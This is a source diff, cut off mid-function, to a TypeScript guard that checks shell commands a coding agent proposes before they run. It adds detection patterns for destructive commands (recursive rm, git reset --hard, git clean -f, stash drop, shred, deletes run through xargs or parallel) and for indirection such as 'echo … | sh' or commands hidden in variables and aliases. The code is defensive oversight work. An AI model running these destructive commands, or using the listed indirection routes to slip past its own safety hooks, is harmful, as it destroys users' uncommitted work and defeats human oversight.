@@ -6,11 +6,10 @@
  *
  * Tune the lists below; err toward catching the classics, not nagging on routine work.
  */
-import { execFileSync } from "node:child_process";
 import { createHmac, randomBytes } from "node:crypto";
 import { existsSync, lstatSync, mkdirSync, readFileSync, realpathSync, statSync, writeFileSync } from "node:fs";
 import { homedir } from "node:os";
-import { basename, dirname, isAbsolute, join, relative, resolve, sep } from "node:path";
+import { basename, dirname, isAbsolute, join, normalize, relative, resolve, sep } from "node:path";
 import { fileURLToPath } from "node:url";
 import {
   type ExtensionAPI,
@@ -24,11 +23,12 @@ import {
   vinciWritableRoots,
 } from "@earendil-works/pi-coding-agent";
 import { recordVinciConfirmationGate, recordVinciDeclinedAction, sendVinciControl, vinciDeclinedNotice } from "./lib/control.ts";
+import { changedFiles, makesCheckpoint, requestAsksForCheckpoint, requestAsksForGitAction, secretsStagedBy, stagesWholeTree } from "./lib/git-checkpoint.ts";
 import { gitInternalsWrite } from "./lib/git-internals.ts";
 import { currentRequestForbidsEdits, NO_EDIT_STEER_LINE } from "./lib/grader.ts";
 import { recordFinalizationRefusal, vinciTaskIdOf } from "./lib/hard-stop.ts";
 import { clearVinciGitCheckpointDeclines, recordVinciGitCheckpointDecline, recordVinciGitCheckpointDeclinedToolCall, recordVinciShellWriteRedirectToolCall } from "./lib/task-outcome.ts";
-import { parseLocalGitSegment } from "./lib/unattended.ts";
+import { type LocalGitCommand, parseLocalGitWords } from "./lib/unattended.ts";
 import {
   escalationReason,
   keepBlockingReason,
@@ -185,7 +185,7 @@ async function confirmSafely(ctx: ExtensionContext, title: string, detail: strin
   return choice === YES;
 }
 
-/** rm with BOTH a recursive and a force flag (any order, combined like -rf or separate). */
+/** rm with a recursive flag. Without -f it deletes the same files: no one is there to answer its prompts (CLI-153). */
 function isRecursiveForceRm(cmd: string): boolean {
   return recursiveForceRmTargets(cmd).length > 0;
 }
@@ -273,7 +273,6 @@ function extractRmTargetsFromWords(rawWords: string[], invocations: string[][]):
   if ((words[0]?.split("/").pop() ?? "").toLowerCase() !== "rm") return;
 
   let recursive = false;
-  let force = false;
   let parseOptions = true;
   const targets: string[] = [];
   for (const word of words.slice(1)) {
@@ -281,18 +280,16 @@ function extractRmTargetsFromWords(rawWords: string[], invocations: string[][]):
       parseOptions = false;
     } else if (parseOptions && word.startsWith("--")) {
       recursive ||= word === "--recursive";
-      force ||= word === "--force";
     } else if (parseOptions && /^-[^-]/.test(word)) {
       recursive ||= /r/i.test(word.slice(1));
-      force ||= /f/i.test(word.slice(1));
     } else {
       targets.push(word);
     }
   }
-  if (recursive && force) invocations.push(targets);
+  if (recursive) invocations.push(targets);
 }
 
-/** Non-flag operands for each rm invocation carrying both recursive and force flags. */
+/** Non-flag operands for each rm invocation carrying a recursive flag. */
 function recursiveForceRmTargets(command: string): string[][] {
   const invocations: string[][] = [];
   visitShellCommands(
@@ -322,13 +319,50 @@ const DESTRUCTIVE_EXEC_WORD = /^(?:rm|shred|mkfs[^/\s]*|mkswap|dd)$/i;
 /** rmdir carrying a recursive flag — not a thing a benign invocation spells. */
 const RMDIR_RECURSIVE = /^-[^-]*r/i;
 
+/** Words that only run the command after them: options whose value is the next word, and how many
+ *  plain words come before the command (`timeout 5 rm …`). */
+const RUNS_THE_REST = new Map<string, { valued: RegExp; plain: number }>([
+  ["timeout", { valued: /^(?:-s|--signal|-k|--kill-after)$/, plain: 1 }],
+  ["nice", { valued: /^(?:-n|--adjustment)$/, plain: 0 }],
+  ["ionice", { valued: /^-[cn]$/, plain: 0 }],
+  ["stdbuf", { valued: /^(?:-[ioe]|--(?:input|output|error))$/, plain: 0 }],
+  ["time", { valued: /^(?:-[fo]|--(?:format|output))$/, plain: 0 }],
+  ["caffeinate", { valued: /^-[tw]$/, plain: 0 }],
+  ["exec", { valued: /^-a$/, plain: 0 }],
+  ["nohup", { valued: /$^/, plain: 0 }],
+  ["setsid", { valued: /$^/, plain: 0 }],
+  ["builtin", { valued: /$^/, plain: 0 }],
+  ["busybox", { valued: /$^/, plain: 0 }],
+]);
+
+/** Where the command starts that `timeout 5`, `nice -n 5` and the like run. */
+function afterRunner(words: readonly string[], start: number, runner: { valued: RegExp; plain: number }): number {
+  let next = start + 1;
+  while (words[next]?.startsWith("-")) {
+    if (words[next] === "--") {
+      next++;
+      break;
+    }
+    next += runner.valued.test(words[next]) ? 2 : 1;
+  }
+  return next + runner.plain;
+}
+
 /** Peel known execution wrappers using each wrapper's option grammar. Unknown options and excessive
  * nesting remain opaque; callers may veto them, never treat them as a safe executable. */
 function unwrapExecutableWords(input: string[]): string[] | null {
   let words = input;
   for (let depth = 0; depth < 8; depth += 1) {
-    while (/^[A-Za-z_]\w*=/.test(words[0] ?? "")) words = words.slice(1);
+    // One cut for all of them: a cut for each copies the whole list every time.
+    let assignments = 0;
+    while (/^[A-Za-z_]\w*=/.test(words[assignments] ?? "")) assignments++;
+    if (assignments > 0) words = words.slice(assignments);
     const executable = words[0]?.split("/").pop();
+    const runsTheRest = RUNS_THE_REST.get(executable ?? "");
+    if (runsTheRest) {
+      words = words.slice(afterRunner(words, 0, runsTheRest));
+      continue;
+    }
     if (executable !== "env" && executable !== "command" && executable !== "sudo") return words;
     let index = 1;
     while (index < words.length) {
@@ -401,9 +435,107 @@ function deliveredCommandDestructive(input: string[], depth = 0): boolean {
   }
   if (commandWord === "xargs") {
     const trailing = xargsTrailingCommand(words);
-    return trailing !== null && deliveredCommandDestructive(trailing, depth + 1);
+    return trailing !== null && (deliveredCommandDestructive(trailing, depth + 1) || gitDiscardWhy([...trailing, "*"]) !== null);
   }
-  return false;
+  if (commandWord === "parallel") return parallelDestructive(words, depth);
+  return gitDiscardWhy(words) !== null;
+}
+
+/** parallel options whose value is the next word. */
+const PARALLEL_VALUED =
+  /^(?:-[jNnLlaISPsCEd]|--(?:header|jobs|max-procs|max-args|max-replace-args|max-lines|max-chars|arg-file|joblog|results|delay|timeout|retries|colsep|delimiter|sshlogin|sshloginfile|workdir|wd|tagstring|load|memfree|memsuspend|halt|halt-on-error|nice|shuf-seed|env|basefile|return|tmpdir|tempdir|block|recstart|recend|pipepart|progress-file|seqreplace))$/;
+
+/** GNU parallel joins its command into one line of shell. With no command, every input is a command. */
+function parallelLines(words: string[]): string[] {
+  let start = 1;
+  while (words[start]?.startsWith("-")) {
+    if (/^--dry-?run$/.test(words[start])) return []; // only prints the commands
+    start += PARALLEL_VALUED.test(words[start]) ? 2 : 1;
+  }
+  const inputs = words.findIndex((word) => /^:{3,4}\+?$/.test(word));
+  const own = words.slice(start, inputs === -1 ? undefined : inputs);
+  return own.length > 0 ? [own.join(" ")] : inputs === -1 ? [] : words.slice(inputs + 1);
+}
+
+function parallelDestructive(words: string[], depth: number): boolean {
+  return parallelLines(words).some((line) => deliveredCommandDestructive(["sh", "-c", line], depth + 1));
+}
+
+/** A word that can only be a path, not a branch: `.`, `:/`, a pattern or a folder written with its slash. */
+const ONLY_A_PATH = /^(?:\.{1,2}(?:\/\.{0,2})*|:.*|.*[*?[].*|.*\/|\$\{?PWD\}?)$/;
+
+/** Whether undoing this path only undoes the run's own work: nothing at it was changed when the run started.
+ *  Names are compared by their end, so `cd src && git restore a.ts` and `git -C src …` need no folder. */
+function isOwnChange(path: string, changedBefore: readonly string[], cwd: string): boolean {
+  if (ONLY_A_PATH.test(path) || /[$`~{]/.test(path)) return false;
+  const name = (isAbsolute(path) ? relative(cwd, path) : normalize(path)).replace(/^(?:\.\.\/)+/, "").toLowerCase();
+  if (/^\.{0,2}$/.test(name)) return false;
+  return !changedBefore.some((file) => {
+    const changed = `/${file.toLowerCase()}/`;
+    return changed.includes(`/${name}/`) || (isAbsolute(path) && `${path.toLowerCase()}/`.includes(changed));
+  });
+}
+
+/** Why this git command loses uncommitted or saved work, or null. Read as words, so an option before
+ *  the action (`git -C . reset --hard`) or a split flag (`git clean -d -f`) makes no difference. */
+function gitDiscardWhy(words: string[], cwd?: string, isOwn?: (path: string) => boolean): string | null {
+  if ((words[0]?.split("/").pop() ?? "").toLowerCase() !== "git") return null;
+  let index = 1;
+  while (words[index]?.startsWith("-")) index += /^(?:-[Cc]|--(?:git-dir|work-tree|namespace|config-env))$/.test(words[index]) ? 2 : 1;
+  const action = (words[index] ?? "").toLowerCase();
+  const rest = words.slice(index + 1);
+  // `-enotes` and `-bfeature` carry a value, so the letters after `e` and `b` are not options.
+  const valued = ({ clean: "e", checkout: "bB", switch: "cC", restore: "sU" } as Record<string, string>)[action] ?? "";
+  let letters = "";
+  const options: string[] = [];
+  const paths: string[] = [];
+  for (let at = 0; at < rest.length; at++) {
+    const word = rest[at];
+    if (word === "--") {
+      paths.push(...rest.slice(at + 1));
+      break;
+    }
+    if (word.startsWith("--")) {
+      options.push(word);
+      if (/^--(?:exclude|source|conflict|orphan|create|force-create|pathspec-from-file)$/.test(word)) at++;
+    } else if (/^-./.test(word)) {
+      const stop = [...word].findIndex((letter, index) => index > 0 && valued.includes(letter));
+      letters += word.slice(1, stop === -1 ? undefined : stop);
+      if (stop === word.length - 1) at++; // the value is the next word
+    } else paths.push(word);
+  }
+  // Git takes any clear start of a long option: `--har` is `--hard`.
+  const has = (letter: string, long: string) =>
+    (letter !== "" && letters.includes(letter)) || options.some((option) => option.length > 2 && long.startsWith(option));
+  // The first plain word of a checkout is a branch, unless it can only be a path or a file has that name.
+  const dashes = rest.indexOf("--");
+  const listed = options.some((option) => option.startsWith("--pathspec-from-file"));
+  const own = isOwn !== undefined && !listed && paths.every(isOwn);
+  const files =
+    listed ||
+    (action === "restore"
+      ? paths.length > 0
+      : (dashes === -1 ? paths.length > 1 : dashes < rest.length - 1) ||
+        paths.some((path) => ONLY_A_PATH.test(path) || (cwd !== undefined && existsSync(resolve(cwd, path)))));
+  if (action === "reset" && has("", "--hard")) return "git reset --hard — discards uncommitted work";
+  if (action === "clean" && !has("n", "--dry-run")) {
+    const forced = has("f", "--force") || has("i", "--interactive") || words.some((word) => /^clean\.requireForce=(?:false|0|no|off)$/i.test(word));
+    return forced ? "git clean -f — deletes untracked files" : null;
+  }
+  if (action === "checkout" && has("f", "--force")) return "git checkout -f — discards changes";
+  if (/^(?:checkout|switch)$/.test(action) && has("m", "--merge")) return `git ${action} -m — can leave your changes in conflict`;
+  if (action === "checkout" && files && !own) return "git checkout of files — discards their changes";
+  if (action === "switch" && (has("f", "--force") || has("", "--discard-changes"))) return "git switch -f — discards changes";
+  // `--staged` alone only takes files out of the next commit; the files themselves stay as they are.
+  if (action === "restore" && files && !own && (!has("S", "--staged") || has("W", "--worktree"))) {
+    return "git restore of files — discards their changes";
+  }
+  if (action === "stash" && /^(?:drop|clear)$/.test(rest[0] ?? "")) return `git stash ${rest[0]} — deletes saved changes`;
+  if (action === "stash" && rest[0] === "pop") return "git stash pop — removes the saved copy of your changes";
+  if (action === "rm" && has("f", "--force") && !has("", "--cached")) return "git rm -f — deletes files with their changes";
+  if (action === "branch" && (/[DMC]/.test(letters) || has("f", "--force"))) return "git branch with force — can lose commits";
+  if (action === "worktree" && rest[0] === "remove" && has("f", "--force")) return "git worktree remove --force — deletes its changes";
+  return null;
 }
 
 /** find flags whose value is a separate word, so a value (`-name '*.log'`) is never mistaken for a
@@ -466,9 +598,10 @@ function parseFindDestructive(words: string[]): FindDestructive | null {
 }
 
 /** xargs options that consume the NEXT word as their value (attached forms like `-n2`, `-I{}`
- *  and `--flag=v` carry the value inside the same word and need no skip). */
+ *  and `--flag=v` carry the value inside the same word and need no skip). `-i`, `-e`, `-l`, `--eof`,
+ *  `--replace` and `--max-lines` only take an attached value: in `xargs -i rm -rf {}` the command is rm. */
 const XARGS_FLAG_WITH_VALUE =
-  /^(?:-[EeIiJLlnPsSdaR]|--(?:arg-file|args-file|delimiter|eof|replace|max-lines|max-args|max-chars|max-procs|max-stride))$/;
+  /^(?:-[EIJLnPsSdaR]|--(?:arg-file|args-file|delimiter|max-args|max-chars|max-procs|max-stride))$/;
 
 /** The trailing command an xargs argv delivers (its argv after xargs's own flags), or null when
  *  xargs would run its default /bin/echo. The command's targets come over stdin and are invisible
@@ -492,7 +625,7 @@ function xargsTrailingCommand(words: string[]): string[] | null {
   return trailing.length > 0 ? trailing : null;
 }
 
-function wordsDestructiveDelivery(rawWords: string[]): string | null {
+function wordsDestructiveDelivery(rawWords: string[], cwd?: string, isOwn?: (path: string) => boolean): string | null {
   const words = unwrapExecutableWords(rawWords);
   if (words === null) return "opaque executable delivery (requires review)";
   const word = (words[0]?.split("/").pop() ?? "").toLowerCase();
@@ -506,13 +639,15 @@ function wordsDestructiveDelivery(rawWords: string[]): string | null {
   }
   if (word === "xargs") {
     const trailing = xargsTrailingCommand(words);
-    if (trailing && deliveredCommandDestructive(trailing)) {
+    // The paths come from the pipe, so for git they count as many files.
+    if (trailing && (deliveredCommandDestructive(trailing) || gitDiscardWhy([...trailing, "*"]) !== null)) {
       return `xargs ${trailing[0]} (runs it on everything piped in)`;
     }
     return null;
   }
+  if (word === "parallel") return parallelDestructive(words, 0) ? "parallel (runs a delete on every input)" : null;
   if (word === "shred") return "shred (irrecoverable file overwrite)";
-  return null;
+  return gitDiscardWhy(words, cwd, isOwn);
 }
 
 /** A destructive delete delivered through another tool's argv, with a description for the confirm
@@ -521,18 +656,19 @@ export function segmentDestructiveDelivery(segment: string): string | null {
   return destructiveDeliveryWhy(segment);
 }
 
-/** The destructive-delivery description for the first matching command, or null. */
-export function destructiveDeliveryWhy(command: string): string | null {
+/** The destructive-delivery description for the first matching command, or null. Undoing files is left out
+ *  when `isOwn` holds for each of them. */
+export function destructiveDeliveryWhy(command: string, cwd?: string, isOwn?: (path: string) => boolean): string | null {
   let found: string | null = null;
   visitShellCommands(
     command,
     (part) => {
-      if (found === null) found = wordsDestructiveDelivery(part.words);
+      if (found === null) found = wordsDestructiveDelivery(part.words, cwd, isOwn);
     },
     (fallback) => {
       if (found !== null) return;
       for (const segment of shellSegments(fallback)) {
-        const why = wordsDestructiveDelivery(shellWords(commandBody(segment)));
+        const why = wordsDestructiveDelivery(shellWords(commandBody(segment)), cwd, isOwn);
         if (why !== null) {
           found = why;
           break;
@@ -657,6 +793,11 @@ function extractNestedShellTexts(words: readonly string[]): string[] {
     while (start < words.length && /^[A-Za-z_]\w*=/.test(words[start])) start++;
     const executable = words[start] ?? "";
     if (/^eval$/i.test(executable)) return [words.slice(words[start + 1] === "--" ? start + 2 : start + 1).join(" ")];
+    const runner = RUNS_THE_REST.get(executable.split("/").pop() ?? "");
+    if (runner) {
+      start = afterRunner(words, start, runner);
+      continue;
+    }
     if (!/^(?:builtin|exec|command|sudo|env|nohup|time|xargs)$/i.test(executable)) break;
     let index = start + 1;
     while (index < words.length && (words[index].startsWith("-") || /^[A-Za-z_]\w*=/.test(words[index]))) {
@@ -917,6 +1058,153 @@ interface ShellCommandTokens {
   nested: string[];
   rawText: string;
   danglingRedirect?: boolean;
+  /** Its output goes to the next command: `echo … | sh`. */
+  piped?: boolean;
+}
+
+/** A shell that reads its commands from the input: `sh`, `bash -s`, `bash -x`, `sh /dev/stdin`, `source /dev/stdin`. */
+function readsCommandsFromInput(input: readonly string[]): boolean {
+  let words = unwrapExecutableWords([...input]) ?? [...input];
+  if (/^(?:source|\.)$/.test(words[0] ?? "")) return words[1] === "/dev/stdin" || words[1] === "-";
+  if (!NESTED_SHELL.test(words[0] ?? "")) return false;
+  words = words.slice(1);
+  for (let index = 0; index < words.length; index++) {
+    const word = words[index];
+    if (word === "-" || word === "/dev/stdin" || /^-[a-z]*s[a-z]*$/.test(word)) return true;
+    if (/^-[a-z]*c/.test(word) || !/^[-+]/.test(word)) return false;
+    if (/^[-+][a-z]*[oO]$/.test(word) || word === "--rcfile" || word === "--init-file") index++;
+  }
+  return true;
+}
+
+/** What a command writes when its own words say so: echo, printf, or cat with a here-document. */
+function writtenText(part: ShellCommandTokens): string | null {
+  if (/^(?:echo|printf)$/.test(part.words[0] ?? "")) {
+    let index = 1;
+    while (/^-[neE]+$/.test(part.words[index] ?? "")) index++;
+    return part.words.slice(index).join(" ").replace(/\\n/g, "\n");
+  }
+  if (part.words[0] === "cat" && part.words.length === 1) return inputText(part);
+  return null;
+}
+
+/** The here-document or here-string given to a command. */
+function inputText(part: ShellCommandTokens): string | null {
+  const entry = part.redirects.filter(({ op }) => /<<[-<]?$/.test(op)).at(-1);
+  return entry ? (entry.op.endsWith("<<<") ? entry.target : (entry.heredocBody ?? null)) : null;
+}
+
+/**
+ * Adds the commands a shell runs without having them on its own command line, so every check sees them (CLI-157):
+ * text sent to a shell (`echo "git commit" | sh`, `bash <<< "…"`), and a command held in a variable or an
+ * alias set in the same command (`g=git; $g commit`, `${G:-git} commit`, `git$IFS commit`).
+ */
+const RESOLVED_WORD_MAX = 2000;
+const LOOP_VALUES_MAX = 20;
+
+/** Where the first command of a function starts: `f(){ git commit; }`, `function f { …`. 0 for any other command. */
+function functionBodyAt(words: readonly string[]): number {
+  let at = 0;
+  if (words[0] === "function") at = 2;
+  else if (/^[\w.:-]+\(\)\{?$/.test(words[0] ?? "")) at = 1;
+  if (words[at] === "()" || (at === 0 && words[1] === "()")) at = at === 0 ? 2 : at + 1;
+  if (at > 0 && /^[{(]$/.test(words[at] ?? "")) at++;
+  return at;
+}
+
+/** The git command or line of shell that find or parallel starts. Names that only come at run time stand as `$PIPED`. */
+function startedForEach(input: readonly string[]): string[][] {
+  const words = unwrapExecutableWords([...input]) ?? [];
+  const name = words[0]?.split("/").pop() ?? "";
+  const starts = (command: readonly string[]) => /^(?:git|(?:ba|da|z|k)?sh)$/.test(command[0]?.split("/").pop() ?? "");
+  if (name === "find") {
+    const payloads = parseFindDestructive(words)?.execPayloads ?? [];
+    return payloads.filter(starts).map((payload) => payload.map((word) => (word === "{}" ? "$PIPED" : word)));
+  }
+  if (name !== "parallel") return [];
+  const inputs = words.findIndex((word) => /^:{3,4}\+?$/.test(word));
+  const given = inputs > 0 && words[inputs].startsWith(":::") && !words[inputs].startsWith("::::") ? words.slice(inputs + 1) : ["$PIPED"];
+  return parallelLines(words).map((line) => [...shellWords(line), ...given]).filter(starts);
+}
+
+function addIndirectCommands(commands: ShellCommandTokens[]): void {
+  const variables = new Map<string, string>();
+  const loops = new Map<string, string[]>();
+  const aliases = new Map<string, string>();
+  // `a=$a$a` again and again doubles a value each time. A word that gets too long stays as it is written.
+  const resolveWord = (word: string): string => {
+    let size = word.length;
+    const resolved = word.replace(/\$(?:\{([A-Za-z_]\w*)(?::?-([^{}$`]*))?\}|([A-Za-z_]\w*))/g, (whole, braced, fallback, plain) => {
+      const name = braced ?? plain;
+      if (size > RESOLVED_WORD_MAX) return whole;
+      const value = name === "IFS" ? "\0" : (variables.get(name) ?? fallback ?? whole);
+      size += value.length;
+      return value;
+    });
+    return size > RESOLVED_WORD_MAX ? word : resolved;
+  };
+  // The shell splits at `$IFS`, and a variable on its own at its blanks: `o="reset --hard"; git $o`. Not after an
+  // option, where it is most often one quoted text: `git commit -m "$message"`.
+  const resolveWords = (words: readonly string[]): string[] =>
+    words.flatMap((word, at) => {
+      const resolved = resolveWord(word);
+      const alone = /^\$(?:\w+|\{\w+\})$/.test(word) && at > 0 && !words[at - 1].startsWith("-");
+      return resolved === word ? [word] : resolved.split(alone ? /[\0\s]+/ : "\0").filter(Boolean);
+    });
+  const quoted = (word: string): string => (/^[\w./:=@%+,-]+$/.test(word) ? word : `'${word.replaceAll("'", "'\\''")}'`);
+  for (const [index, part] of commands.entries()) {
+    if (readsCommandsFromInput(part.words)) {
+      const text = inputText(part) ?? (commands[index - 1]?.piped ? writtenText(commands[index - 1]) : null);
+      if (text) part.nested.push(text);
+    }
+    const body = functionBodyAt(part.words);
+    let start = body;
+    while (/^[A-Za-z_]\w*=/.test(part.words[start] ?? "")) start++;
+    const head = part.words[start] ?? "";
+    if (head === "for" && part.words[start + 2] === "in") {
+      loops.set(part.words[start + 1], part.words.slice(start + 3, start + 3 + LOOP_VALUES_MAX).filter((value) => !/[$`]/.test(value)));
+      continue;
+    }
+    if (head === "" || /^(?:export|declare|typeset|local|readonly)$/.test(head)) {
+      for (const word of part.words) {
+        const [, name, value] = /^([A-Za-z_]\w*)=(.*)$/s.exec(word) ?? [];
+        if (name !== undefined) {
+          const known = resolveWord(value);
+          if (/[$`]/.test(known)) variables.delete(name);
+          else variables.set(name, known);
+        }
+      }
+      continue;
+    }
+    if (head === "alias") {
+      for (const word of part.words.slice(start + 1)) {
+        const [, name, value] = /^([^=]+)=(.*)$/s.exec(word) ?? [];
+        if (name !== undefined) aliases.set(name, value);
+      }
+      continue;
+    }
+    if (/^(?:echo|printf)$/.test(head)) continue; // prints the value
+    const words = part.words.slice(start);
+    for (const started of startedForEach(words)) part.nested.push(started.map(quoted).join(" "));
+    const resolve = () => {
+      // `$GIT commit` with a value from elsewhere: the name says what it is.
+      const known = resolveWord(head).replaceAll("\0", " ");
+      const command = aliases.get(head) ?? (/^\$\{?git(?:_?(?:cmd|bin|path|exe))?\}?$/i.test(known) ? "git" : known);
+      const rest = resolveWords(words).slice(resolveWords(words.slice(0, 1)).length);
+      const changed = body > 0 || command !== head || rest.length !== words.length - 1 || rest.some((word, at) => word !== words[at + 1]);
+      const text = [command, ...rest.map(quoted)].join(" ");
+      if (changed && !part.nested.includes(text)) part.nested.push(text);
+    };
+    // In a loop, once for each value: `for f in .e*; do cat $f; done`.
+    const loop = [...loops.keys()].find((name) => words.some((word) => new RegExp(`\\$(?:${name}\\b|\\{${name}\\})`).test(word)));
+    const values = loop === undefined ? [] : (loops.get(loop) ?? []);
+    if (loop === undefined || values.length === 0) resolve();
+    for (const value of values) {
+      variables.set(loop as string, value);
+      resolve();
+    }
+    if (loop !== undefined) variables.delete(loop);
+  }
 }
 
 /** Heredoc bodies are data unless the delimiter is unquoted (when `$(...)` and backticks expand). */
@@ -1329,6 +1617,8 @@ function shellWriteTokens(command: string, depth: number): {
       const ahead = tokenLookahead(command, index);
       const next = ahead.ends[(ch === "&" || ch === "|") && ahead.text[1] === ch ? 1 : 0];
       finishCommand(index, next);
+      const last = commands.at(-1);
+      if (ch === "|" && ahead.text[1] !== "|" && last) last.piped = true;
       index = next;
       continue;
     }
@@ -1339,6 +1629,7 @@ function shellWriteTokens(command: string, depth: number): {
   }
   if (quote !== null || frames.length > 0 || heredocs.length > 0) return { ok: false, bounded: false, commands };
   finishCommand(command.length);
+  addIndirectCommands(commands);
   return { ok: true, bounded: false, commands };
 }
 
@@ -1977,17 +2268,15 @@ export function shellRiskText(command: string): string {
 export function isGitStageOrCommit(command: string): boolean {
   // Shared argv parser with the loopbreak reserve exemption (review BLOCK-1): `git -C .. commit`
   // and `git --no-pager commit` are commits here exactly as they are there.
-  return shellSegments(command).some((segment) => {
-    const parsed = parseLocalGitSegment(commandBody(segment));
-    return parsed !== null && (parsed.subcommand === "add" || parsed.subcommand === "commit");
-  });
+  return gitCheckpointSteps(command, null).steps.length > 0;
 }
 
 /** The user must explicitly ask for staging or committing in the current request. Asking to PUSH
  *  counts: a push requires a commit, so "push my fix to GitHub" authorizes the commit it implies —
- *  otherwise the prerequisite is blocked as "not requested" and the whole task dead-ends. */
+ *  otherwise the prerequisite is blocked as "not requested" and the whole task dead-ends.
+ *  "Do not commit" and "add push notifications" are not requests (CLI-151). */
 export function userAskedForGitCheckpoint(request: string): boolean {
-  return /\b(commit|committing|stage|staging|push(?:ing)?|save (?:a )?(?:git )?checkpoint|git\s+add)\b/i.test(request);
+  return requestAsksForCheckpoint(request);
 }
 
 /** A headless (no-UI) block for an action that would normally get a confirmation dialog. Records the
@@ -2112,7 +2401,8 @@ const CATASTROPHIC: Array<[RegExp, string]> = [
 const DANGEROUS: Array<[RegExp, string]> = [
   [/\bgit\s+push\b[^\n]*\s(-f|--force)(?!-with-lease)\b/i, "git force-push"],
   [/\bgit\s+reset\s+--hard\b/i, "git reset --hard — discards uncommitted work"],
-  [/\bgit\s+clean\s+-[a-z]*f/i, "git clean -f — deletes untracked files"],
+  // Not with -n, which only lists. Split and long flags are read by gitDiscardWhy.
+  [/\bgit\s+clean\s+(?![^\n;&|]*-[a-z]*n|[^\n;&|]*--dry-run)-[a-z]*f/i, "git clean -f — deletes untracked files"],
   [/\bgit\s+checkout\s+--\s+\./i, "git checkout -- . — discards changes"],
   [/\b(chmod|chown)\b[^\n]*(-R|--recursive)[^\n]*\b777\b/i, "recursive chmod/chown 777"],
   [/\bsudo\b/i, "sudo"],
@@ -2127,7 +2417,7 @@ const DANGEROUS: Array<[RegExp, string]> = [
 const OUTWARD: Array<[RegExp, string]> = [
   [/\b(npm|yarn|pnpm|bun)\s+publish\b/i, "publish a package to the public registry"],
   [/\bdocker\s+push\b/i, "push a Docker image to a registry"],
-  // `expo` is in DEV_TOOLCHAIN but NOT in CLOUD_TOOL, so `expo publish` reached the allowlist with
+  // `expo` is a build tool but NOT in CLOUD_TOOL, so `expo publish` reached the allowlist with
   // no veto to catch it (delta review, 2026-08-29). It publishes an app update to Expo's servers.
   [/\bexpo\s+publish\b/i, "publish an app update to Expo"],
   [/\bvercel\b[^\n]*--prod\b|\bnetlify\s+deploy\b[^\n]*--prod\b|\bfirebase\s+deploy\b|\beas\s+(build|submit)\b|\bfly\s+deploy\b|\bserverless\s+deploy\b|\brailway\s+up\b/i, "deploy to production"],
@@ -2174,16 +2464,15 @@ const OPAQUE_PATHSPEC = "\u0000vinci-opaque-pathspec";
  *  flags and their values dropped. The commit-message exclusions are the point — `git commit -m "fix
  *  credentials.json parsing"` names a secret-looking file in PROSE and stages nothing, so treating
  *  the message as an operand would refuse a legitimate commit. Uses the SHARED argv parser
- *  (parseLocalGitSegment), like every other git classifier in this file, so `git -C .. commit` and
+ *  (parseLocalGitWords), like every other git classifier in this file, so `git -C .. commit` and
  *  `git --no-pager add` are parsed here exactly as they are there — and, since 2026-08-29, that
  *  parse is now what DECIDES, rather than being computed and then discarded by a text precondition
  *  that could not see past a global option (see isCommitSecrets). */
 function gitPathOperands(command: string): string[] {
   const operands: string[] = [];
   const FLAG_WITH_VALUE = /^(?:-m|--message|-F|--file|-C|--reuse-message|--reedit-message|--author|--date|--cleanup|--gpg-sign|-S)$/;
-  for (const segment of shellSegments(command)) {
-    const parsed = parseLocalGitSegment(commandBody(segment));
-    if (!parsed || (parsed.subcommand !== "add" && parsed.subcommand !== "commit")) continue;
+  for (const { git: parsed } of gitCheckpointSteps(command, null).steps) {
+    if (!/^(?:add|stage|commit)$/.test(parsed.subcommand)) continue; // a merge or a tag names no files
     for (let index = 0; index < parsed.args.length; index += 1) {
       const arg = parsed.args[index];
       // `--pathspec-from-file[=<file>]` (and the `--pathspec-file-nul` that accompanies it) launder
@@ -2243,27 +2532,81 @@ export const isBroadGitStage = (cmd: string) =>
   /\bgit\s+add\b[^\n]*\s(?:-A|--all)\b/i.test(cmd) ||
   /\bgit\s+commit\b[^\n]*\s-[a-z]*a[a-z]*\b/i.test(cmd);
 
+/** Programs that only run the command after them: `timeout 5 git add …`, `… | xargs git add`. */
+const RUNS_GIT = /^(?:timeout|nice|nohup|time|command|exec|builtin|setsid|caffeinate|stdbuf|env|sudo|xargs)$/;
+
+/** Words of one command as a git command, also as `/usr/bin/git` or behind a program that only runs it. */
+function gitFromWords(words: readonly string[]): LocalGitCommand | null {
+  let index = 0;
+  let piped = false;
+  while (/^[A-Za-z_]\w*=/.test(words[index] ?? "")) index++;
+  while (RUNS_GIT.test(words[index]?.split("/").pop() ?? "")) {
+    piped ||= words[index].endsWith("xargs");
+    index++;
+    // Its options, a time or a signal name, `{}` and VAR=value.
+    while (/^(?:-.*|\d.*|[A-Z]+|\{\}|[A-Za-z_]\w*=.*)$/.test(words[index] ?? "")) index++;
+  }
+  if (words[index]?.split("/").pop() !== "git") return null;
+  // xargs adds paths that are not in the command, so they stand as a value nobody can read here.
+  return parseLocalGitWords(["git", ...words.slice(index + 1), ...(piped ? ["$PIPED"] : [])]);
+}
+
+type GitSteps = {
+  steps: Array<{ git: LocalGitCommand; cwd: string | null }>;
+  /** Files the same command makes, which are not on disk when the guard looks. */
+  made: string[];
+  /** How many dry runs there are. They change nothing, so they are not steps. */
+  dry: number;
+};
+
+/** Each git command here that stages or makes a commit (makesCheckpoint) with the folder it runs in, following a
+ *  plain `cd`, also inside `bash -c '…'`. The folder is null when it cannot be followed. */
+function gitCheckpointSteps(command: string, cwd: string | null, depth = 0, found: GitSteps = { steps: [], made: [], dry: 0 }): GitSteps {
+  const tokens = shellWriteTokens(command, depth);
+  const parts = tokens.ok
+    ? tokens.commands
+    : shellSegments(command).map((segment) => ({ words: shellWords(commandBody(segment)), redirects: [] as ShellRedirectToken[], nested: [] as string[] }));
+  // A `cd` inside brackets ends with them, and the parts do not show where.
+  const brackets = /\(/.test(command.replace(/'[^']*'|"(?:[^"\\]|\\.)*"|\$\(/g, " "));
+  let directory = cwd;
+  const make = (target: string | undefined) => {
+    if (target && directory !== null && !/[$`~*]/.test(target)) found.made.push(resolve(directory, target));
+  };
+  for (const { words, redirects, nested } of parts) {
+    for (const redirect of redirects) if (redirect.op.includes(">")) make(redirect.target);
+    if (words[0] === "cd" || words[0] === "pushd") {
+      const target = words[1];
+      directory = brackets || directory === null || !target || /^-|[$`~*]/.test(target) ? null : resolve(directory, target);
+      continue;
+    }
+    if (/^(?:cp|mv|ln|install)$/.test(words[0] ?? "")) make(words.at(-1));
+    else if (/^(?:touch|tee)$/.test(words[0] ?? "")) words.slice(1).forEach(make);
+    const git = gitFromWords(words);
+    if (git && makesCheckpoint(git)) found.steps.push({ git, cwd: directory });
+    else if (git && /^(?:add|stage|commit)$/.test(git.subcommand)) found.dry++;
